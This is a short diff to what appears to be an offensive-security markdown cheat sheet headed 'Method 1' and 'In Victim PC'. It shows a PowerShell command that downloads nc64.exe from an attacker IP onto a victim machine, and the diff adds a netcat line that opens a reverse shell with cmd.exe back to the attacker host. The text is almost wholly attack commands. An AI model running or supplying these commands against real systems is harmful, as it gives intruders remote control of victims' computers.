@@ -5,6 +5,7 @@
 ## Method 1
 ## In Victim PC
 * powershell “wget http://attacker_ip/nc64.exe -OutFile nc64.exe”
+* `nc64.exe attacker-ip <PORT> -e cmd.exe`
 
 ## Method 2
 ### In attacker PC
